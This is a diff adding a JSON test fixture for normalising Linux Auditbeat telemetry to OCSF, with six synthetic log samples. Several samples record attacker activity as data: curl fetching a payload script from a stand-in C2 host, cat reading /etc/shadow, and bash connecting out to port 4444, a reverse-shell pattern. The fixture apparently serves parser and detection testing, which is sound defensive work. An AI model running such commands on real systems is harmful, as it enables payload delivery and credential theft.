@@ -1,0 +1,22 @@
+{
+  "id": "linux_auditbeat_json",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Linux Auditbeat JSON",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (JSON) for Linux Auditbeat JSON [wave3]",
+  "expected_format": "json",
+  "expected_class_uids": [
+    1007
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "process.name"
+  ],
+  "samples": [
+    "{\"@timestamp\":\"2026-11-28T14:22:01.112Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"executed\",\"category\":[\"process\"],\"outcome\":\"success\"},\"host\":{\"name\":\"srv-app-01.corp.example.com\"},\"auditd\":{\"sequence\":41201,\"result\":\"success\",\"data\":{\"syscall\":\"execve\",\"tty\":\"pts0\",\"exit\":\"0\"}},\"process\":{\"pid\":18204,\"ppid\":18190,\"name\":\"curl\",\"executable\":\"/usr/bin/curl\",\"args\":[\"curl\",\"-fsSL\",\"https://c2.example.net/payload.sh\"],\"working_directory\":\"/tmp\"},\"user\":{\"id\":\"1002\",\"name\":\"svc_app\",\"audit\":{\"id\":\"1001\",\"name\":\"alice\"}}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:05.224Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"opened-file\",\"category\":[\"file\"],\"outcome\":\"success\"},\"host\":{\"name\":\"srv-app-01.corp.example.com\"},\"auditd\":{\"sequence\":41202,\"result\":\"success\",\"data\":{\"syscall\":\"openat\",\"key\":\"identity_watch\"}},\"file\":{\"path\":\"/etc/shadow\",\"owner\":\"root\",\"mode\":\"0640\"},\"process\":{\"pid\":18220,\"name\":\"cat\",\"executable\":\"/usr/bin/cat\"},\"user\":{\"id\":\"0\",\"name\":\"root\",\"audit\":{\"id\":\"1001\",\"name\":\"alice\"}}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:10.336Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"connected-to\",\"category\":[\"network\"],\"outcome\":\"success\"},\"host\":{\"name\":\"srv-app-01.corp.example.com\"},\"auditd\":{\"sequence\":41203,\"result\":\"success\",\"data\":{\"syscall\":\"connect\"}},\"destination\":{\"ip\":\"203.0.113.199\",\"port\":4444},\"process\":{\"pid\":18244,\"name\":\"bash\",\"executable\":\"/usr/bin/bash\"},\"user\":{\"id\":\"1002\",\"name\":\"svc_app\"}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:15.448Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"logged-in\",\"category\":[\"authentication\"],\"outcome\":\"failure\"},\"host\":{\"name\":\"bastion-01.corp.example.com\"},\"auditd\":{\"sequence\":41204,\"result\":\"fail\",\"data\":{\"acct\":\"root\",\"terminal\":\"ssh\"}},\"source\":{\"ip\":\"203.0.113.77\"},\"user\":{\"name\":\"root\"}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:20.560Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"executed\",\"category\":[\"process\"],\"outcome\":\"success\"},\"host\":{\"name\":\"bastion-01.corp.example.com\"},\"auditd\":{\"sequence\":41205,\"result\":\"success\",\"data\":{\"syscall\":\"execve\",\"key\":\"priv_esc\"}},\"process\":{\"pid\":19102,\"ppid\":19090,\"name\":\"sudo\",\"executable\":\"/usr/bin/sudo\",\"args\":[\"sudo\",\"systemctl\",\"restart\",\"sshd\"]},\"user\":{\"id\":\"0\",\"name\":\"root\",\"audit\":{\"id\":\"1002\",\"name\":\"bob\"}}}",
+    "{\"@timestamp\":\"2026-11-28T14:22:25.672Z\",\"ecs\":{\"version\":\"8.11.0\"},\"agent\":{\"type\":\"auditbeat\",\"version\":\"8.15.2\"},\"event\":{\"module\":\"auditd\",\"action\":\"changed-file-attributes\",\"category\":[\"file\"],\"outcome\":\"success\"},\"host\":{\"name\":\"srv-web-02.corp.example.com\"},\"auditd\":{\"sequence\":41206,\"result\":\"success\",\"data\":{\"syscall\":\"chmod\",\"key\":\"perm_mod\"}},\"file\":{\"path\":\"/tmp/agent\",\"mode\":\"0755\"},\"process\":{\"pid\":20411,\"name\":\"chmod\",\"executable\":\"/usr/bin/chmod\"},\"user\":{\"id\":\"1002\",\"name\":\"svc_app\"}}"
+  ]
+}
